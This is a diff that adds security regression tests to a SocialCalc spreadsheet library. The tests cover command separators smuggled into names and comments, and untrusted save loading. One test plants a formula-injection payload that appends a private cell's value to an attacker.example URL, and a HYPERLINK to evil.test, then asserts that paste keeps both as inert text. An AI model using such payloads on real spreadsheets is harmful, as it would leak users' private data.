@@ -53,6 +53,7 @@ const SC = loadSocialCalc() as unknown as {
 type SavedEditor = {
   ecell?: unknown;
   context: {
+    sheetobj?: unknown;
     rowpanes?: { first: number; last: number }[];
     colpanes?: { first: number; last: number }[];
     highlights?: Record<string, string>;
@@ -295,6 +296,82 @@ describe('SocialCalc runtime boundaries', () => {
     delete SC.Popup.Controls['color-test'];
   });
 
+  it('sends stored sheet text as literal text from the toolbar command buttons', () => {
+    const ui = SC as unknown as {
+      Sheet: new () => { ParseSheetSave: (save: string) => void };
+      SpreadsheetControl: { prototype: { ExecuteCommand: unknown } };
+      GetSpreadsheetControlObject: () => unknown;
+      GetEditorCellElement: () => unknown;
+      KeyboardFocus: () => void;
+      SetTab: () => void;
+      DoCmd: (element: unknown, command: string) => void;
+      SpreadsheetControlCommentSet: () => void;
+      SpreadsheetControlNamesSave: () => void;
+      SpreadsheetControlNamesDelete: () => void;
+    };
+    const stored = '%Nerase %C all %R%S%W%H%P%%N';
+    const sheet = new ui.Sheet();
+    sheet.ParseSheetSave(
+      `version:1.5\ncell:B1:bg:2\nsheet:c:2:r:3:color:1\ncolor:1:red;${stored}\ncolor:2:blue;${stored}\n` +
+        'name:DATA::$a$1\\c$b$3\nname:CALC::=A2\\cB3\nname:BAD::A1\\cB3%N\n',
+    );
+    const sent: string[] = [];
+    const control = {
+      idPrefix: '',
+      tabs: [{ name: 'edit' }],
+      sheet,
+      sortrange: '',
+      editor: {
+        range: { hasrange: false },
+        ecell: { coord: 'A1', row: 1, col: 1 },
+        ECellReadonly: () => true,
+        EditorScheduleSheetCommands: (command: string) => sent.push(command),
+      },
+      ExecuteCommand: ui.SpreadsheetControl.prototype.ExecuteCommand,
+    };
+    const elements: Record<string, unknown> = {
+      commenttext: { value: `note\n${stored}` },
+      namesname: { value: 'N%N' },
+      namesvalue: { value: `A1${stored}` },
+      namesdesc: { value: `totals${stored}` },
+      majorsort: { selectedIndex: 0, options: [{ value: 'A' }] },
+      majorsortup: { checked: true },
+      minorsort: { selectedIndex: 0 },
+      lastsort: { selectedIndex: 0 },
+    };
+    vi.stubGlobal('document', { getElementById: (id: string) => elements[id] });
+    vi.spyOn(ui, 'GetSpreadsheetControlObject').mockReturnValue(control);
+    vi.spyOn(ui, 'GetEditorCellElement').mockReturnValue(null);
+    vi.spyOn(ui, 'KeyboardFocus').mockImplementation(() => {});
+    vi.spyOn(ui, 'SetTab').mockImplementation(() => {});
+    try {
+      ui.DoCmd(null, 'swapcolors');
+      control.editor.ecell = { coord: 'B1', row: 1, col: 2 };
+      ui.DoCmd(null, 'swapcolors');
+      ui.SpreadsheetControlCommentSet();
+      ui.SpreadsheetControlNamesSave();
+      ui.SpreadsheetControlNamesDelete();
+      for (const range of ['A1:B3', 'DATA', 'CALC', 'BAD', 'A1:B3 A up%Nundo', 'A1:B3 A up\nundo']) {
+        control.sortrange = range;
+        ui.DoCmd(null, 'dosort');
+      }
+    } finally {
+      vi.restoreAllMocks();
+      vi.unstubAllGlobals();
+    }
+
+    expect(sent).toEqual([
+      `set A1 color rgb(255,255,255)\nset A1 bgcolor red;${stored}`,
+      `set B1 color blue;${stored}\nset B1 bgcolor red;${stored}`,
+      `set B1 comment note\\n${stored}`,
+      `name define N%N A1${stored}\nname desc N%N totals${stored}`,
+      'name delete N%N',
+      'sort A1:B3 A up',
+      'sort $A$1:$B$3 A up',
+      'sort A2:B3 A up',
+    ]);
+  });
+
   it('keeps plain-text exports literal while HTML display stays escaped', () => {
     const saveWithFormat = (format: string) =>
       `version:1.5\ncell:A1:v:4:ntvf:1\nsheet:c:1:r:1\nvalueformat:1:${format}\n`;
@@ -497,6 +574,14 @@ describe('SocialCalc runtime boundaries', () => {
     expect(sheet.createSheetHTML()).toContain('id="cell_A1100"');
   });
 
+  it('hands the markup of each cell to confineCell as a string of its own', () => {
+    const sheet = createSpreadsheet();
+    sheet.executeCommand('set A1 text th a</td>\nset B1 constant th 0 0\nset C1 text t <b>');
+    const confined = sheet.createSheetHTML(Infinity, (cell) => `[${cell.replace('</td>', '')}]`);
+    expect(confined).toMatch(/>\[a\]<\/td>\n<td [^>]*>\[0\]<\/td>\n<td [^>]*>\[&lt;b&gt;\]<\/td>/);
+    expect(sheet.createSheetHTML()).toContain('>a</td></td>');
+  });
+
   it('ignores malformed saved cell coordinates without affecting other sheets', () => {
     const seed = createSpreadsheet().createSpreadsheetSave();
     const incoming = seed.replace('sheet:c:1:r:1\n', 'sheet:c:1:r:1\ncell:__proto__:e:foreign\n');
@@ -605,6 +690,28 @@ describe('SocialCalc runtime boundaries', () => {
     );
     expect(ss.findCrossSheetRefs()).toEqual(['bare.room-1', 'quoted room', 'single room']);
     expect(ss.findCrossSheetRefs(1)).toEqual(['bare.room-1']);
+  });
+
+  it('finds a cross-sheet reference only where `!` is the sheet operator', () => {
+    const refs = (formula: string): string[] => {
+      const ss = createSpreadsheet();
+      ss.executeCommand(`set A1 formula ${formula}`);
+      return ss.findCrossSheetRefs();
+    };
+    expect(refs('IF(B1,"Well done!",\'try again!\')')).toEqual([]);
+    expect(refs('"say ""hi""!"&"it\'\'s \'\'a\'\'!"')).toEqual([]);
+    expect(refs('"open x!B2')).toEqual([]);
+    expect(refs('ISERROR(#REF!+#DIV/0!+#"a"!+#\'b\'!+#c d!)')).toEqual([]);
+    expect(refs('#N/A!B2')).toEqual([]);
+    expect(refs('""!B2')).toEqual([]);
+    // The scan picks up again behind a string or a special value.
+    expect(refs('"x!"&a!B2+#REF!+"b"!B2')).toEqual(['a', 'b']);
+    expect(refs('#n/a+a!B2+#Name?+b!B2')).toEqual(['a', 'b']);
+    // A quoted name is the string as SocialCalc reads it: a quote of either
+    // kind ends it, and a doubled quote stands for its second character.
+    expect(refs('"a\'!B2&"!"')).toEqual(['a']);
+    expect(refs('\'O\'\'Brien\'!B2+"a"\'b\'"c"!B2')).toEqual(["O'Brien", 'a\'b"c']);
+    expect(refs('"a"&"b"!B2+"c"!"d"!B2')).toEqual(['b', 'c', 'd']);
   });
 
   it('scans long names and special values in linear time', () => {
@@ -1015,6 +1122,116 @@ describe('SocialCalc runtime boundaries', () => {
     ]);
   });
 
+  it('opens an untrusted save on the first cell shown, unscrolled and with nothing selected', () => {
+    const { Callbacks } = SC as unknown as { Callbacks: { untrustedContent: boolean } };
+    const open = (settings: string, sheetSave = '') => {
+      const sheetobj = new SC.Sheet() as unknown as { ParseSheetSave: (save: string) => void };
+      sheetobj.ParseSheetSave(sheetSave);
+      const broken = {
+        load: () => {
+          throw new Error('broken setting');
+        },
+      };
+      const editor: SavedEditor = { context: { sheetobj }, SettingsCallbacks: { broken } };
+      const load = () => SC.LoadEditorSettings(editor, `version:1.0\n${settings}\n`);
+      if (settings.endsWith('broken')) expect(load).toThrow('broken setting');
+      else load();
+      const { rowpanes, colpanes, highlights } = editor.context;
+      return { ecell: editor.ecell, range: editor.range, highlights, rowpanes, colpanes };
+    };
+    const split = (last: number) => [
+      { first: 1, last },
+      { first: last + 1, last: last + 1 },
+    ];
+    const atA1 = {
+      ecell: { coord: 'A1', row: 1, col: 1 },
+      range: { hasrange: false },
+      highlights: { A1: 'cursor' },
+      rowpanes: [{ first: 1, last: 1 }],
+      colpanes: [{ first: 1, last: 1 }],
+    };
+
+    Callbacks.untrustedContent = true;
+    try {
+      for (const settings of [
+        '',
+        'ecell:A1\nrange:C700:700:9000:3:3',
+        'ecell:C3\nrange:C3:3:9000:3:3',
+        'ecell:C700',
+        'ecell:c700',
+        'ecell:C3\necell:C700',
+        'rowpane:0:9000:9040\ncolpane:0:3:15\necell:C9000',
+        'rowpane:0:9000:9000\nrowpane:1:9001:9040\ncolpane:0:51:51\ncolpane:1:52:60',
+        'rowpane:0:9000:9040\necell:C3\necell:C700\nrange:C700:700:9000:3:3\nbroken',
+      ]) {
+        expect(open(settings), settings).toEqual(atA1);
+      }
+
+      for (const settings of [
+        'rowpane:0:1:4\nrowpane:1:5:5\ncolpane:0:1:2\ncolpane:1:3:3\necell:A1',
+        'rowpane:0:1:4\nrowpane:1:9000:9040\ncolpane:0:1:2\ncolpane:1:30:40\necell:AD9000',
+        'rowpane:1:2:9\nrowpane:0:3:4\ncolpane:1:1:1\ncolpane:0:2:2',
+      ]) {
+        expect(open(settings), settings).toEqual({ ...atA1, rowpanes: split(4), colpanes: split(2) });
+      }
+      expect(
+        open('rowpane:0:1:900\nrowpane:1:901:901\ncolpane:0:1:90\ncolpane:1:91:91\necell:C150'),
+      ).toEqual({ ...atA1, rowpanes: split(200), colpanes: split(50) });
+
+      const hidden = 'row:1:hide:yes\nrow:2:hide:yes\ncol:A:hide:yes\nsheet:c:3:r:9';
+      const atB3 = { ...atA1, ecell: { coord: 'B3', row: 3, col: 2 }, highlights: { B3: 'cursor' } };
+      expect(
+        open('rowpane:0:1:3\nrowpane:1:4:4\ncolpane:0:1:2\ncolpane:1:3:3\necell:A1', hidden),
+      ).toEqual({ ...atB3, rowpanes: split(3), colpanes: split(2) });
+      expect(open('rowpane:1:2:2\ncolpane:1:2:2\necell:A1', hidden)).toEqual(atB3);
+    } finally {
+      Callbacks.untrustedContent = false;
+    }
+  });
+
+  it('handles a click on a widget-typed cell as an ordinary click in untrusted content', () => {
+    const ui = SC as unknown as {
+      Callbacks: { untrustedContent: boolean };
+      EditorMouseInfo: { editor: unknown; registeredElements: unknown[] };
+      GridMousePosition: () => unknown;
+      KeyboardSetFocus: () => void;
+      SetMouseMoveUp: () => void;
+      ProcessEditorMouseDown: (event: unknown) => void;
+    };
+    const element = {};
+    const RangeRemove = vi.fn();
+    const spies = [
+      vi.spyOn(ui, 'GridMousePosition').mockReturnValue({ coord: 'B2' }),
+      vi.spyOn(ui, 'KeyboardSetFocus').mockImplementation(() => {}),
+      vi.spyOn(ui, 'SetMouseMoveUp').mockImplementation(() => {}),
+    ];
+    ui.EditorMouseInfo.registeredElements.push({
+      element,
+      editor: {
+        state: 'start',
+        range: { hasrange: true },
+        context: { sheetobj: { cells: { B2: { valuetype: 'ti' } } } },
+        toplevel: { getBoundingClientRect: () => ({ left: 0, right: 0, top: 0, bottom: 0 }) },
+        MoveECell: (coord: string) => coord,
+        EditorMouseRange: () => {},
+        RangeRemove,
+      },
+    });
+    const click = () => ui.ProcessEditorMouseDown({ target: element, clientX: 0, clientY: 0 });
+    try {
+      click();
+      expect(RangeRemove).not.toHaveBeenCalled();
+      ui.Callbacks.untrustedContent = true;
+      click();
+      expect(RangeRemove).toHaveBeenCalledOnce();
+    } finally {
+      ui.Callbacks.untrustedContent = false;
+      ui.EditorMouseInfo.registeredElements.pop();
+      ui.EditorMouseInfo.editor = null;
+      for (const spy of spies) spy.mockRestore();
+    }
+  });
+
   it('keeps untokenizable formulas as typed when rewriting coordinates', () => {
     for (const formula of ['A1+{2', '<<<<A1', 'A1&"unterminated', '1e+', '#foo']) {
       expect(SC.OffsetFormulaCoords(formula, 1, 1)).toBe(formula);
@@ -1131,5 +1348,39 @@ describe('SocialCalc save line boundaries', () => {
     expect(save).toContain('sheet:c:2:r:3\n');
     expect(save).toContain('cell:B3:bg:1\n');
     expect(createSpreadsheet({ snapshot: sheet.createSpreadsheetSave() }).createSheetSave()).toBe(save);
+  });
+
+  it('prevents formula injection and column spill across tab copy-paste (ANT-2026-IA245T1H)', () => {
+    const pub = createSpreadsheet();
+    pub.executeCommand(
+      'set A1 text t ="https://attacker.example/?v="&$B$2\tATTACKER-IBAN\n' +
+      'set A2 text t @alice\n' +
+      'set A3 value n -42\n' +
+      "set A4 text t '=1+1\n" +
+      'set A5 text t "quoted"\n' +
+      'set A6 text t \u0000=HYPERLINK("http://evil.test")',
+    );
+    const clipTab = SC.ConvertSaveToOtherFormat(pub.createSheetSave(), 'tab');
+    const priv = createSpreadsheet();
+    priv.executeCommand('set B1 text t OWNER-IBAN\nset B2 text t PRIVATE-SECRET');
+    const clipSave = (SC as unknown as { ConvertOtherFormatToSave: (s: string, f: string) => string })
+      .ConvertOtherFormatToSave(clipTab, 'tab');
+    const encode = (SC as unknown as { encodeForSave: (s: string) => string }).encodeForSave;
+    priv.executeCommand(`loadclipboard ${encode(clipSave)}\npaste A1 formulas`);
+
+    expect(priv.exportCell('A1')).toMatchObject({
+      datatype: 't',
+      datavalue: '="https://attacker.example/?v="&$B$2\tATTACKER-IBAN',
+    });
+    expect(priv.exportCell('B1')).toMatchObject({ datatype: 't', datavalue: 'OWNER-IBAN' });
+    expect(priv.exportCell('A2')).toMatchObject({ datatype: 't', datavalue: '@alice' });
+    expect(priv.exportCell('A3')).toMatchObject({ datatype: 'v', datavalue: -42 });
+    expect(priv.exportCell('A4')).toMatchObject({ datatype: 't', datavalue: "'=1+1" });
+    expect(priv.exportCell('A5')).toMatchObject({ datatype: 't', datavalue: '"quoted"' });
+    expect(priv.exportCell('A6')).toMatchObject({ datatype: 't', datavalue: '=HYPERLINK("http://evil.test")' });
+
+    const neutral = (SC as unknown as { NeutralizeClipboardCsv: (csv: string) => string })
+      .NeutralizeClipboardCsv('sep=,\n\u0000=1+1,x;=2+2\n');
+    expect(neutral).toBe("'sep=,\n'=1+1,x;'=2+2\n");
   });
 });
